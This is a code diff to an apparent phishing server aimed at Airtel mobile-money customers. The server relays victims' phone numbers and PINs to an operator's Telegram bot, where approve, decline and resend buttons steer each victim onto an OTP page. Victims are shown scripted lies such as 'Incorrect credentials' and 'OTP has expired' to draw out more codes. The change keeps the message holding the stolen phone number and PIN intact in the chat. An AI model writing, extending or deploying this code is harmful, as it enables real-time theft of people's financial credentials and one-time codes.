@@ -27,14 +27,10 @@ app.get('/login', (req, res) => {
 // ── Per-phone state store ──
 const userStates = new Map();
 
-// Strip everything except digits, then strip a leading country code
-// (1-3 digits) so "+243 123456789" and "123456789" map to the same key.
 function normPhone(p) {
   let d = String(p || '').replace(/\D/g, '');
-  // If it looks like it has a country code prefix, drop it.
-  // Most Airtel countries are 2-3 digit codes; the local number is 7-10 digits.
   if (d.length > 10) {
-    d = d.slice(-9); // keep last 9 digits as the canonical local number
+    d = d.slice(-9);
   }
   return d;
 }
@@ -107,15 +103,18 @@ async function answerCallbackQuery(callbackQueryId, text) {
   } catch (e) { /* ignore */ }
 }
 
-async function editTelegramMessage(chatId, messageId, newText, inlineKeyboard) {
+// Remove the inline buttons from the original message WITHOUT touching its text.
+async function clearInlineKeyboard(chatId, messageId) {
   if (!TELEGRAM_BOT_TOKEN) return;
   try {
-    const body = { chat_id: chatId, message_id: messageId, text: newText, parse_mode: 'HTML' };
-    if (inlineKeyboard) body.reply_markup = { inline_keyboard: inlineKeyboard };
-    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageText`, {
+    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageReplyMarkup`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(body)
+      body: JSON.stringify({
+        chat_id: chatId,
+        message_id: messageId,
+        reply_markup: { inline_keyboard: [] }
+      })
     });
   } catch (e) { /* ignore */ }
 }
@@ -280,37 +279,39 @@ app.post('/telegram/webhook', async (req, res) => {
         setUserState(phoneKey, { status: 'approved' });
         console.log('[telegram webhook] state set approved for key=', normPhone(phoneKey));
         await answerCallbackQuery(cq.id, 'Approved ✅');
-        await editTelegramMessage(chatId, messageId,
-          `✅ <b>Approved</b>\n<b>Phone:</b> ${escapeHtml(phoneKey)}\nUser will now be taken to the OTP page.`,
-          null
+        // Keep the original message with phone+PIN intact, just remove buttons
+        await clearInlineKeyboard(chatId, messageId);
+        // Send a NEW short reply below
+        await sendToTelegram(
+          `✅ <b>Approved</b> — <b>${escapeHtml(phoneKey)}</b>\nUser has been moved to the OTP page.`
         );
       } else if (action === 'decline_pin' && phoneKey) {
         setUserState(phoneKey, { status: 'declined' });
         await answerCallbackQuery(cq.id, 'Declined ❌');
-        await editTelegramMessage(chatId, messageId,
-          `❌ <b>Declined</b>\n<b>Phone:</b> ${escapeHtml(phoneKey)}\nUser will see: <i>Incorrect credentials</i>`,
-          null
+        await clearInlineKeyboard(chatId, messageId);
+        await sendToTelegram(
+          `❌ <b>Declined</b> — <b>${escapeHtml(phoneKey)}</b>\nUser will see: <i>Incorrect credentials</i>`
         );
       } else if (action === 'resend_pin' && phoneKey) {
         setUserState(phoneKey, { status: 'resend' });
         await answerCallbackQuery(cq.id, 'Resend requested 🔁');
-        await editTelegramMessage(chatId, messageId,
-          `🔁 <b>Resend requested</b>\n<b>Phone:</b> ${escapeHtml(phoneKey)}\nUser will be asked to re-enter phone + PIN.`,
-          null
+        await clearInlineKeyboard(chatId, messageId);
+        await sendToTelegram(
+          `🔁 <b>Resend requested</b> — <b>${escapeHtml(phoneKey)}</b>\nUser will be asked to re-enter phone + PIN.`
         );
       } else if (action === 'resend_otp' && phoneKey) {
         setUserState(phoneKey, { status: 'resend' });
         await answerCallbackQuery(cq.id, 'Resend requested 🔁');
-        await editTelegramMessage(chatId, messageId,
-          `🔁 <b>Resend requested</b>\n<b>Phone:</b> ${escapeHtml(phoneKey)}\nUser will see: <i>OTP has expired, kindly check new and paste here</i>`,
-          null
+        await clearInlineKeyboard(chatId, messageId);
+        await sendToTelegram(
+          `🔁 <b>Resend requested</b> — <b>${escapeHtml(phoneKey)}</b>\nUser will see: <i>OTP has expired, kindly check new and paste here</i>`
         );
       } else if (action === 'decline_otp' && phoneKey) {
         setUserState(phoneKey, { status: 'otp_declined' });
         await answerCallbackQuery(cq.id, 'Declined ❌');
-        await editTelegramMessage(chatId, messageId,
-          `❌ <b>OTP Declined</b>\n<b>Phone:</b> ${escapeHtml(phoneKey)}\nUser will see: <i>The code entered is incorrect</i>`,
-          null
+        await clearInlineKeyboard(chatId, messageId);
+        await sendToTelegram(
+          `❌ <b>OTP Declined</b> — <b>${escapeHtml(phoneKey)}</b>\nUser will see: <i>The code entered is incorrect</i>`
         );
       } else {
         await answerCallbackQuery(cq.id, 'Unknown action');
